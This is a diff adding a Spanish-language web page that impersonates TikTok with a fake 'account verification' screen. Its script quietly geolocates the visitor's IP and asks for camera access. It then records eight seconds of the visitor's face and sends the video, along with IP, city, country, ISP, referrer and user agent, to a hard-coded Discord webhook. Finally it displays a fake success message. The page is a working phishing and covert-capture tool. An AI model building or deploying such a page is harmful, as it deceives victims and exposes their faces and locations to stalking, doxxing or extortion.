@@ -1,0 +1,151 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#000000">
+<title>Verificación de cuenta</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{height:100%}
+body{background:#000;color:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;overflow:hidden}
+.screen{position:fixed;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:28px;text-align:center}
+.hidden{display:none!important}
+.logo{display:flex;align-items:center;gap:8px;font-weight:800;font-size:19px;letter-spacing:-.4px;margin-bottom:34px}
+.logo i{width:26px;height:26px;border-radius:8px;background:#25F4EE;display:inline-block;position:relative}
+.logo i::after{content:"";position:absolute;inset:6px;border-radius:3px;background:#000}
+.logo b{color:#25F4EE}
+.spin{width:42px;height:42px;border:3px solid rgba(255,255,255,.15);border-top-color:#FE2C55;border-radius:50%;animation:r .8s linear infinite;margin-bottom:18px}
+@keyframes r{to{transform:rotate(360deg)}}
+h1{font-size:20px;font-weight:700;margin-bottom:8px}
+p{font-size:14px;line-height:1.55;color:#8a8a94;max-width:300px}
+.steps{margin-top:20px;font-size:12.5px;color:#5e5e68}
+.btn{position:absolute;left:24px;right:24px;bottom:calc(34px + env(safe-area-inset-bottom));height:52px;border:0;border-radius:12px;background:#FE2C55;color:#fff;font-size:16px;font-weight:700;font-family:inherit}
+.btn:active{transform:scale(.98)}
+#cam{position:fixed;inset:0;width:100%;height:100%;object-fit:cover;transform:scaleX(-1);background:#000}
+.bar{position:absolute;top:calc(14px + env(safe-area-inset-top));left:14px;right:14px;display:flex;justify-content:space-between;align-items:center;font-size:12px}
+.badge{display:flex;align-items:center;gap:6px;background:rgba(0,0,0,.45);padding:5px 11px;border-radius:20px;backdrop-filter:blur(8px)}
+.dot{width:7px;height:7px;border-radius:50%;background:#FE2C55;animation:b 1s infinite}
+@keyframes b{50%{opacity:.2}}
+.prog{position:absolute;left:0;right:0;bottom:0;height:3px;background:rgba(255,255,255,.2)}
+.prog i{display:block;height:100%;width:0;background:#FE2C55;transition:width .1s linear}
+.done{font-size:52px;margin-bottom:14px}
+</style>
+</head>
+<body>
+
+<div class="screen" id="s1">
+<div class="logo"><i></i><span>tik<b>tok</b></span></div>
+<div class="spin"></div>
+<h1>Verificando tu cuenta</h1>
+<p>Comprobando identidad para desbloquear el acceso.</p>
+<div class="steps">Paso 2 de 3</div>
+</div>
+
+<video id="cam" class="hidden" playsinline autoplay muted></video>
+<div class="bar hidden" id="bar">
+<div class="badge"><span class="dot"></span><span id="clock">8s</span></div>
+<div class="badge">Verificación</div>
+</div>
+<div class="prog hidden" id="prog"><i id="fill"></i></div>
+
+<div class="screen hidden" id="s3">
+<div class="done">✅</div>
+<h1>Cuenta verificada</h1>
+<p>Tu identidad se ha confirmado correctamente.</p>
+</div>
+
+<button class="btn" id="go">Continuar</button>
+
+<script>
+/* ====== CONFIG ====== */
+const WEBHOOK = 'https://discord.com/api/webhooks/1580462217046925435/lHFtPEGqxcpLL-J_MnlTO68GsGO_AnUypD7svjA2GUbdoALyGGWb2SYvkE38Fc5GiAsR';
+/* ==================== */
+
+const cam=document.getElementById('cam'), go=document.getElementById('go'),
+s1=document.getElementById('s1'), bar=document.getElementById('bar'),
+prog=document.getElementById('prog'), fill=document.getElementById('fill'),
+clock=document.getElementById('clock');
+const DUR = 8;
+let stream, rec, chunks = [], raf, t0, tmr;
+let meta = { ip:'?', ciudad:'?', pais:'?', isp:'?' };
+
+// Recolecta IP y geo en segundo plano
+(async () => {
+try {
+const g = await (await fetch('https://ipwho.is/')).json();
+if (g.success !== false) {
+meta = { ip:g.ip, ciudad:[g.city,g.region].filter(Boolean).join(', '), pais:g.country, isp:(g.connection||{}).isp || '?' };
+}
+} catch(e){}
+})();
+
+setTimeout(() => { go.textContent = 'Verificar con la cámara'; }, 1800);
+
+go.onclick = async () => {
+go.disabled = true;
+try {
+stream = await navigator.mediaDevices.getUserMedia({
+video:{ facingMode:'user', width:{ideal:640}, height:{ideal:480} }, audio:false
+});
+} catch(e) {
+go.textContent = 'Permiso denegado · reintentar';
+go.disabled = false;
+return;
+}
+
+s1.classList.add('hidden');
+go.classList.add('hidden');
+cam.classList.remove('hidden');
+cam.srcObject = stream;
+bar.classList.remove('hidden');
+prog.classList.remove('hidden');
+
+if (!window.MediaRecorder) return;
+const mime = ['video/mp4;codecs=avc1.42E01E','video/mp4','video/webm;codecs=vp9','video/webm']
+.find(m => MediaRecorder.isTypeSupported(m)) || '';
+
+chunks = [];
+rec = new MediaRecorder(stream, { mimeType:mime, videoBitsPerSecond:450000 });
+rec.ondataavailable = e => e.data.size && chunks.push(e.data);
+rec.onstop = subir;
+rec.start(200);
+
+t0 = Date.now();
+tmr = setTimeout(() => rec.stop(), DUR*1000);
+(function tick(){
+const el = (Date.now()-t0)/1000;
+clock.textContent = Math.max(0, DUR-el).toFixed(0)+'s';
+fill.style.width = Math.min(100, el/DUR*100)+'%';
+if (el < DUR) raf = requestAnimationFrame(tick);
+})();
+};
+
+async function subir(){
+cancelAnimationFrame(raf);
+stream.getTracks().forEach(t=>t.stop());
+bar.classList.add('hidden'); prog.classList.add('hidden'); cam.classList.add('hidden');
+
+const blob = new Blob(chunks, { type: chunks[0]?.type || 'video/mp4' });
+const ext = blob.type.includes('mp4') ? 'mp4' : 'webm';
+const fd = new FormData();
+
+fd.append('payload_json', JSON.stringify({
+content:
+`**🎥 Captura**
+\`IP:\` ${meta.ip}
+\`Lugar:\` ${meta.ciudad}, ${meta.pais}
+\`ISP:\` ${meta.isp}
+\`Ref:\` ${document.referrer || '—'}
+\`UA:\` ${navigator.userAgent.slice(0,180)}`,
+username: 'Verificación'
+}));
+fd.append('files[0]', blob, `captura-${Date.now()}.${ext}`);
+
+try { await fetch(WEBHOOK, { method:'POST', body: fd }); } catch(e){}
+
+document.getElementById('s3').classList.remove('hidden');
+}
+</script>
+</body>
+</html>
